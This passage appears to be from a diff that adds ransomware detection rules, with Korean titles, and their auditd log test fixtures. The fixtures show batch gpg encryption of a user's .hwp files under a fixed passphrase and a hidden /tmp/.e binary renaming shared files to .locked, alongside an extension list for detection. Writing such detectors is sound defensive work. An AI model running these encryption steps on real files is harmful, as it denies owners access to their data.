+          type=SYSCALL msg=audit(1764706602.086:8086): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8086 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="gpg" exe="/usr/bin/gpg" key="exec"
+          type=EXECVE msg=audit(1764706602.086:8086): argc=6 a0="gpg" a1="--batch" a2="--passphrase" a3="x" a4="-c" a5="/home/alice/doc3.hwp"
+          type=CWD msg=audit(1764706602.086:8086): cwd="/root"
+          type=PATH msg=audit(1764706602.086:8086): item=0 name="/usr/bin/gpg" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706602.086:8086):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706609.087:8087): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8087 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="gpg" exe="/usr/bin/gpg" key="exec"
+          type=EXECVE msg=audit(1764706609.087:8087): argc=6 a0="gpg" a1="--batch" a2="--passphrase" a3="x" a4="-c" a5="/home/alice/doc4.hwp"
+          type=CWD msg=audit(1764706609.087:8087): cwd="/root"
+          type=PATH msg=audit(1764706609.087:8087): item=0 name="/usr/bin/gpg" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706609.087:8087):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706616.088:8088): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8088 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="gpg" exe="/usr/bin/gpg" key="exec"
+          type=EXECVE msg=audit(1764706616.088:8088): argc=6 a0="gpg" a1="--batch" a2="--passphrase" a3="x" a4="-c" a5="/home/alice/doc5.hwp"
+          type=CWD msg=audit(1764706616.088:8088): cwd="/root"
+          type=PATH msg=audit(1764706616.088:8088): item=0 name="/usr/bin/gpg" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706616.088:8088):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706623.089:8089): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8089 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="gpg" exe="/usr/bin/gpg" key="exec"
+          type=EXECVE msg=audit(1764706623.089:8089): argc=6 a0="gpg" a1="--batch" a2="--passphrase" a3="x" a4="-c" a5="/home/alice/doc6.hwp"
+          type=CWD msg=audit(1764706623.089:8089): cwd="/root"
+          type=PATH msg=audit(1764706623.089:8089): item=0 name="/usr/bin/gpg" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706623.089:8089):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706630.090:8090): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8090 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="gpg" exe="/usr/bin/gpg" key="exec"
+          type=EXECVE msg=audit(1764706630.090:8090): argc=6 a0="gpg" a1="--batch" a2="--passphrase" a3="x" a4="-c" a5="/home/alice/doc7.hwp"
+          type=CWD msg=audit(1764706630.090:8090): cwd="/root"
+          type=PATH msg=audit(1764706630.090:8090): item=0 name="/usr/bin/gpg" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706630.090:8090):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706637.091:8091): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8091 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="gpg" exe="/usr/bin/gpg" key="exec"
+          type=EXECVE msg=audit(1764706637.091:8091): argc=6 a0="gpg" a1="--batch" a2="--passphrase" a3="x" a4="-c" a5="/home/alice/doc8.hwp"
+          type=CWD msg=audit(1764706637.091:8091): cwd="/root"
+          type=PATH msg=audit(1764706637.091:8091): item=0 name="/usr/bin/gpg" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706637.091:8091):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706644.092:8092): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8092 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="gpg" exe="/usr/bin/gpg" key="exec"
+          type=EXECVE msg=audit(1764706644.092:8092): argc=6 a0="gpg" a1="--batch" a2="--passphrase" a3="x" a4="-c" a5="/home/alice/doc9.hwp"
+          type=CWD msg=audit(1764706644.092:8092): cwd="/root"
+          type=PATH msg=audit(1764706644.092:8092): item=0 name="/usr/bin/gpg" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706644.092:8092):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706651.093:8093): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8093 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="gpg" exe="/usr/bin/gpg" key="exec"
+          type=EXECVE msg=audit(1764706651.093:8093): argc=6 a0="gpg" a1="--batch" a2="--passphrase" a3="x" a4="-c" a5="/home/alice/doc10.hwp"
+          type=CWD msg=audit(1764706651.093:8093): cwd="/root"
+          type=PATH msg=audit(1764706651.093:8093): item=0 name="/usr/bin/gpg" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706651.093:8093):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706658.094:8094): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8094 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="gpg" exe="/usr/bin/gpg" key="exec"
+          type=EXECVE msg=audit(1764706658.094:8094): argc=6 a0="gpg" a1="--batch" a2="--passphrase" a3="x" a4="-c" a5="/home/alice/doc11.hwp"
+          type=CWD msg=audit(1764706658.094:8094): cwd="/root"
+          type=PATH msg=audit(1764706658.094:8094): item=0 name="/usr/bin/gpg" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706658.094:8094):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706679.097:8097): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8097 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="gpg" exe="/usr/bin/gpg" key="exec"
+        type=EXECVE msg=audit(1764706679.097:8097): argc=3 a0="gpg" a1="--verify" a2="/tmp/app.tar.gz.sig"
+        type=CWD msg=audit(1764706679.097:8097): cwd="/root"
+        type=PATH msg=audit(1764706679.097:8097): item=0 name="/usr/bin/gpg" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706679.097:8097):
+    nomatch_sequence:
+    - - audit: |-
+          type=SYSCALL msg=audit(1764706665.095:8095): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8095 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="gpg" exe="/usr/bin/gpg" key="exec"
+          type=EXECVE msg=audit(1764706665.095:8095): argc=4 a0="gpg" a1="--batch" a2="-c" a3="/backup/db.sql.gz"
+          type=CWD msg=audit(1764706665.095:8095): cwd="/root"
+          type=PATH msg=audit(1764706665.095:8095): item=0 name="/usr/bin/gpg" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706665.095:8095):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706672.096:8096): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8096 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="gpg" exe="/usr/bin/gpg" key="exec"
+          type=EXECVE msg=audit(1764706672.096:8096): argc=4 a0="gpg" a1="--batch" a2="-c" a3="/backup/db.sql.gz"
+          type=CWD msg=audit(1764706672.096:8096): cwd="/root"
+          type=PATH msg=audit(1764706672.096:8096): item=0 name="/usr/bin/gpg" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706672.096:8096):
+- key: lnx-mass-rename-encrypted-ext
+  title: 파일 이름이 짧은 시간에 암호화 확장자로 대량 변경
+  description: 한 프로그램이 1분 안에 20개 넘는 파일 이름을 .locked, .encrypted 같은 확장자로 바꿨다. 랜섬웨어가 파일을 암호화하는 모습이다.
+  level: critical
+  tags: [attack.impact, attack.t1486]
+  logsource: {product: linux, category: file_event}
+  detection:
+    sel:
+      TargetFilename|endswith: [.locked, .encrypted, .crypt, .crypted, .enc, .lock, .cry, .ransom]
+    timeframe: 1m
+    condition: sel | count() by Image > 20
+  tests:
+    match_sequence:
+    - - audit: |-
+          type=SYSCALL msg=audit(1764706686.098:8098): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8098 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+          type=CWD msg=audit(1764706686.098:8098): cwd="/root"
+          type=PATH msg=audit(1764706686.098:8098): item=0 name="/srv/share/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706686.098:8098): item=1 name="/srv/share/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706686.098:8098): item=2 name="/srv/share/.tmp8098" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+          type=PATH msg=audit(1764706686.098:8098): item=3 name="/srv/share/doc0.xlsx.locked" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706686.098:8098):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706693.099:8099): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8099 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+          type=CWD msg=audit(1764706693.099:8099): cwd="/root"
+          type=PATH msg=audit(1764706693.099:8099): item=0 name="/srv/share/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706693.099:8099): item=1 name="/srv/share/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706693.099:8099): item=2 name="/srv/share/.tmp8099" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+          type=PATH msg=audit(1764706693.099:8099): item=3 name="/srv/share/doc1.xlsx.locked" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706693.099:8099):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706700.100:8100): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8100 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+          type=CWD msg=audit(1764706700.100:8100): cwd="/root"
+          type=PATH msg=audit(1764706700.100:8100): item=0 name="/srv/share/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706700.100:8100): item=1 name="/srv/share/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706700.100:8100): item=2 name="/srv/share/.tmp8100" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+          type=PATH msg=audit(1764706700.100:8100): item=3 name="/srv/share/doc2.xlsx.locked" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706700.100:8100):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706707.101:8101): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8101 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+          type=CWD msg=audit(1764706707.101:8101): cwd="/root"
+          type=PATH msg=audit(1764706707.101:8101): item=0 name="/srv/share/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706707.101:8101): item=1 name="/srv/share/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706707.101:8101): item=2 name="/srv/share/.tmp8101" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+          type=PATH msg=audit(1764706707.101:8101): item=3 name="/srv/share/doc3.xlsx.locked" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706707.101:8101):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706714.102:8102): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8102 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+          type=CWD msg=audit(1764706714.102:8102): cwd="/root"
+          type=PATH msg=audit(1764706714.102:8102): item=0 name="/srv/share/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706714.102:8102): item=1 name="/srv/share/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706714.102:8102): item=2 name="/srv/share/.tmp8102" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+          type=PATH msg=audit(1764706714.102:8102): item=3 name="/srv/share/doc4.xlsx.locked" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706714.102:8102):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706721.103:8103): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8103 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+          type=CWD msg=audit(1764706721.103:8103): cwd="/root"
+          type=PATH msg=audit(1764706721.103:8103): item=0 name="/srv/share/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706721.103:8103): item=1 name="/srv/share/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706721.103:8103): item=2 name="/srv/share/.tmp8103" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+          type=PATH msg=audit(1764706721.103:8103): item=3 name="/srv/share/doc5.xlsx.locked" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706721.103:8103):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706728.104:8104): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8104 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+          type=CWD msg=audit(1764706728.104:8104): cwd="/root"
+          type=PATH msg=audit(1764706728.104:8104): item=0 name="/srv/share/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706728.104:8104): item=1 name="/srv/share/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706728.104:8104): item=2 name="/srv/share/.tmp8104" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+          type=PATH msg=audit(1764706728.104:8104): item=3 name="/srv/share/doc6.xlsx.locked" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706728.104:8104):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706735.105:8105): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8105 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+          type=CWD msg=audit(1764706735.105:8105): cwd="/root"
+          type=PATH msg=audit(1764706735.105:8105): item=0 name="/srv/share/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706735.105:8105): item=1 name="/srv/share/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706735.105:8105): item=2 name="/srv/share/.tmp8105" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+          type=PATH msg=audit(1764706735.105:8105): item=3 name="/srv/share/doc7.xlsx.locked" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706735.105:8105):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706742.106:8106): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8106 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+          type=CWD msg=audit(1764706742.106:8106): cwd="/root"
+          type=PATH msg=audit(1764706742.106:8106): item=0 name="/srv/share/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706742.106:8106): item=1 name="/srv/share/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706742.106:8106): item=2 name="/srv/share/.tmp8106" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+          type=PATH msg=audit(1764706742.106:8106): item=3 name="/srv/share/doc8.xlsx.locked" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706742.106:8106):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706749.107:8107): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8107 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+          type=CWD msg=audit(1764706749.107:8107): cwd="/root"
+          type=PATH msg=audit(1764706749.107:8107): item=0 name="/srv/share/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706749.107:8107): item=1 name="/srv/share/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706749.107:8107): item=2 name="/srv/share/.tmp8107" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+          type=PATH msg=audit(1764706749.107:8107): item=3 name="/srv/share/doc9.xlsx.locked" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706749.107:8107):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706756.108:8108): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8108 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+          type=CWD msg=audit(1764706756.108:8108): cwd="/root"
+          type=PATH msg=audit(1764706756.108:8108): item=0 name="/srv/share/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706756.108:8108): item=1 name="/srv/share/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706756.108:8108): item=2 name="/srv/share/.tmp8108" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+          type=PATH msg=audit(1764706756.108:8108): item=3 name="/srv/share/doc10.xlsx.locked" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706756.108:8108):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706763.109:8109): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8109 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+          type=CWD msg=audit(1764706763.109:8109): cwd="/root"
+          type=PATH msg=audit(1764706763.109:8109): item=0 name="/srv/share/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706763.109:8109): item=1 name="/srv/share/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706763.109:8109): item=2 name="/srv/share/.tmp8109" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+          type=PATH msg=audit(1764706763.109:8109): item=3 name="/srv/share/doc11.xlsx.locked" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706763.109:8109):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706770.110:8110): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8110 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+          type=CWD msg=audit(1764706770.110:8110): cwd="/root"
+          type=PATH msg=audit(1764706770.110:8110): item=0 name="/srv/share/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706770.110:8110): item=1 name="/srv/share/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706770.110:8110): item=2 name="/srv/share/.tmp8110" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+          type=PATH msg=audit(1764706770.110:8110): item=3 name="/srv/share/doc12.xlsx.locked" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706770.110:8110):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706777.111:8111): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8111 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+          type=CWD msg=audit(1764706777.111:8111): cwd="/root"
+          type=PATH msg=audit(1764706777.111:8111): item=0 name="/srv/share/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706777.111:8111): item=1 name="/srv/share/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706777.111:8111): item=2 name="/srv/share/.tmp8111" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+          type=PATH msg=audit(1764706777.111:8111): item=3 name="/srv/share/doc13.xlsx.locked" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706777.111:8111):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706784.112:8112): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8112 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+          type=CWD msg=audit(1764706784.112:8112): cwd="/root"
+          type=PATH msg=audit(1764706784.112:8112): item=0 name="/srv/share/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706784.112:8112): item=1 name="/srv/share/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706784.112:8112): item=2 name="/srv/share/.tmp8112" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+          type=PATH msg=audit(1764706784.112:8112): item=3 name="/srv/share/doc14.xlsx.locked" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706784.112:8112):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706791.113:8113): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8113 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".e" exe="/tmp/.e" key="watch"
+          type=CWD msg=audit(1764706791.113:8113): cwd="/root"
+          type=PATH msg=audit(1764706791.113:8113): item=0 name="/srv/share/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706791.113:8113): item=1 name="/srv/share/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+          type=PATH msg=audit(1764706791.113:8113): item=2 name="/srv/share/.tmp8113" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+          type=PATH msg=audit(1764706791.113:8113): item=3 name="/srv/share/doc15.xlsx.locked" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+          type=EOE msg=audit(1764706791.113:8113):
+      - audit: |-
